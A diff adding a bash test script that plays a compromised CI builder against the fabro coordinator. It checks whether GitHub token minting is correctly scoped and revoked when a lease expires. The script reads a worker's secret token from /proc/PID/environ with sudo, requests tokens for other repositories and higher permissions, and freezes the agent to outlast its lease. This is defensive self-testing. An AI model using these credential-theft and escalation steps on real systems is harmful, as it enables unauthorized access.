@@ -1,0 +1,71 @@
+#!/usr/bin/env bash
+# Play a compromised builder (needs the GitHub App setup: sim/c2-github app).
+# Submits one task, and on the agent VM that takes it, steals the worker's
+# token from its process and uses it the way an attacker would:
+#   1. while the run's lease is live: ask the coordinator for GitHub tokens
+#      for the run's repository, for another repository, and for permissions
+#      the run does not have; use the one it gets against GitHub;
+#   2. freeze the agent (its worker keeps running) until the lease expires;
+#   3. use the stolen GitHub token again, and ask for a new one.
+# Prints HTTP statuses only, never a token.
+#   C2_GH_REPO=OWNER/REPO sim/c2-gh-attack [NN]
+set -euo pipefail
+. "$(dirname "$0")/config"
+repo=${C2_GH_REPO:?set C2_GH_REPO=OWNER/REPO}
+owner=${repo%/*} name=${repo#*/}
+task=${1:-07}
+id=$("$SIM_DIR/c2-gh-submit" "$task" | awk '{print $NF}')
+echo "Submitted task $task as run $id; waiting for an agent to start it..."
+taker=
+for _ in $(seq 30); do
+    for vm in $(virsh list --name | grep -E "^$PREFIX-a[0-9]+$"); do
+        on "$vm" "journalctl -u fabro-agent -o cat --no-pager | grep -q 'took run $id'" 2>/dev/null && taker=$vm
+    done
+    [[ -n $taker ]] && break; sleep 2
+done
+[[ -n $taker ]] || die "No agent took run $id."
+sleep 8   # let the worker get going
+ttl=$(on "$C2_COORD" 'sed -n "s/^FABRO_WORKER_LEASE_TTL_SECS=//p" ~/.fabro/runtime.env')
+echo "Agent $taker runs it. Attacking from $taker (lease TTL ${ttl}s):"
+on "$taker" bash -s -- "$id" "$(c2_url)" "$owner" "$name" "$ttl" <<'REMOTE'
+set -u
+RUN=$1 C=$2 OWNER=$3 NAME=$4 TTL=$5
+A=$(systemctl show -p MainPID --value fabro-agent)
+W=$(pgrep -P "$A" | head -1)
+WT=$(sudo tr '\0' '\n' < /proc/$W/environ | sed -n 's/^FABRO_WORKER_TOKEN=//p')
+[ -n "$WT" ] || { echo "no worker token found"; exit 1; }
+out=$(mktemp)
+mint() { # REPO PERMISSION LEVEL
+    curl -s -o "$out" -w '%{http_code}' -X POST -H "Authorization: Bearer $WT" \
+        -H 'Content-Type: application/json' "$C/api/v1/runs/$RUN/github-token" \
+        -d "{\"owner\":\"$OWNER\",\"repositories\":[\"$1\"],\"permissions\":{\"$2\":\"$3\"}}"
+}
+github() { # TOKEN: read the target repository's tasks
+    curl -s -o /dev/null -w '%{http_code}' -H "Authorization: Bearer $1" \
+        -H 'Accept: application/vnd.github+json' -H 'User-Agent: fabro-remote-workers-demo' \
+        "https://api.github.com/repos/$OWNER/$NAME/contents/tasks"
+}
+reason() { python3 -c 'import json,sys; e=json.load(open(sys.argv[1])).get("errors",[{}]); print(e[0].get("detail",""))' "$out" 2>/dev/null; }
+row() { printf '  %-52s %s\n' "$1" "$2"; }
+echo "While the lease is live:"
+code=$(mint "$NAME" contents read)
+T=$(python3 -c 'import json,sys; print(json.load(open(sys.argv[1])).get("token",""))' "$out")
+row "token for $OWNER/$NAME, contents: read" "HTTP $code"
+row "  that token reads the repository on GitHub" "HTTP $(github "$T")"
+code=$(mint not-this-run contents read); row "token for $OWNER/not-this-run" "HTTP $code  $(reason)"
+code=$(mint "$NAME" administration write); row "token with administration: write" "HTTP $code  $(reason)"
+code=$(mint "$NAME" workflows write); row "token with workflows: write" "HTTP $code  $(reason)"
+echo "Freezing the agent (its worker keeps running) for $((TTL + 7))s..."
+sudo kill -STOP "$A"; sleep $((TTL + 7))
+echo "After the lease expired:"
+row "the stolen GitHub token reads the repository" "HTTP $(github "$T")"
+code=$(mint "$NAME" contents read); row "a new token for $OWNER/$NAME" "HTTP $code  $(reason)"
+sudo kill -CONT "$A"; sleep 8
+row "worker still running after the agent resumed" "$(kill -0 "$W" 2>/dev/null && echo yes || echo no)"
+rm -f "$out"
+REMOTE
+echo
+echo "Coordinator's log for run $id:"
+on "$C2_COORD" "journalctl -u fabro-server -o cat --no-pager --since '-5min'" |
+    grep -E "$id|Revoked" | grep -E "Minted|Refused|worker lost|Revoked" |
+    sed -E 's/^[^ ]+ +//; s/fabro_server::[a-z_:]+: //; s/run_id=[^ ]+ //; s/expires_at=.*//' | tail -8
